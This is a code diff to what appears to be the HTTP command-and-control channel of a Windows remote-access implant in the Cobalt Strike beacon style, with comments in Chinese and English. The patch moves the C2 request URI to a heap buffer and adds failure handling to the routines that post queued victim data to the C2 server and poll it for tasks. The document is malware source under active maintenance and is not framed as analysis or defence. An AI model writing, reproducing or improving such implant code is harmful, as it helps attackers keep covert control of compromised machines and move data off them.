@@ -220,7 +220,7 @@ BOOL http_request_isOK(HINTERNET request) {
 /* 如果有数据要发送则发送数据 */
 void http_post_maybe(char * hook) {
 	LPCSTR accept[2] = { "*/*", NULL };
-	char myuri[1024]  = {0};
+	char * myuri;
 	char myid[128]   = {0};
 	HINTERNET request;
 	profile   myprofile = {0};
@@ -235,12 +235,28 @@ void http_post_maybe(char * hook) {
 	}
 	KD("ch: post flush len=", (long)http_post_len);
 
+	/* the request URI is two HTTP field slots - on the heap for the length of
+	   this request (#286: was a 1024-byte stack array) */
+	myuri = (char *)malloc(HTTP_URI_MAX);
+	if (myuri == NULL)
+		return;
+
 	/* 将ID转换为字符串，因为它是POST请求的参数 */
 	_snprintf(myid, 128, "%d", bigsession.myid);
 
 	/* 设置配置文件、应用POST请求转换并拼出请求URI（公共组装，见 channel_http_common.h） */
-	http_assemble_request(&myprofile, myuri, hook, SETTING_C2_POSTREQ,
-	                      myid, (int)strlen(myid), http_post_buffer, http_post_len, 1);
+	if (!http_assemble_request(&myprofile, myuri, hook, SETTING_C2_POSTREQ,
+	                           myid, (int)strlen(myid), http_post_buffer, http_post_len, 1)) {
+		/* the queued data cannot go out with this profile: drop it first - the
+		   error frame is queued in the same buffer - then say so */
+		{
+			int dropped = http_post_len;
+			http_post_len = 0;
+			http_assemble_failed(dropped);
+		}
+		free(myuri);
+		return;
+	}
 
 	token_guard_start();
 
@@ -269,6 +285,8 @@ void http_post_maybe(char * hook) {
 	profile_free(&myprofile, http_post_len);
 
 	http_post_len = 0;
+
+	free(myuri);
 
 	token_guard_stop();
 }
@@ -331,7 +349,7 @@ int _http_get(char * hook, sessdata * meta, char * buffer, int max) {
 	DWORD downloaded = 0;
 	unsigned int read = 0;
 	profile myprofile   = {0};
-	char    myuri[1024] = {0};
+	char * myuri;
 
 	if (connect_h == NULL) {
 		KD("ch: get fail connect=NULL", 0);
@@ -339,13 +357,21 @@ int _http_get(char * hook, sessdata * meta, char * buffer, int max) {
 	}
 	KD("ch: get cycle", 0);
 
+	/* the request URI is two HTTP field slots - on the heap for this request (#286) */
+	myuri = (char *)malloc(HTTP_URI_MAX);
+	if (myuri == NULL)
+		return -1;
+
 	/* 设置配置文件、应用GET请求转换并拼出请求URI（公共组装，见 channel_http_common.h） */
-	http_assemble_request(&myprofile, myuri, hook, SETTING_C2_REQUEST,
-	                      meta->data, meta->length, NULL, 0, 0);
+	if (!http_assemble_request(&myprofile, myuri, hook, SETTING_C2_REQUEST,
+	                           meta->data, meta->length, NULL, 0, 0)) {
+		free(myuri);
+		return -1;
+	}
 
 	/* 打开请求 */
-	// dlog("channel._http_get - Opening and sending request for uri: %s \n", myuri);
 	request = HttpOpenRequestA(connect_h, setting_ptr(SETTING_C2_VERB_GET), myuri, NULL, NULL, accept, httpflags, dummyContext);
+	free(myuri);
 	KD("ch: open gle=", (long)GetLastError());
 	KD("ch: open req=", (long)(request != NULL));
 	fixRequest(request);
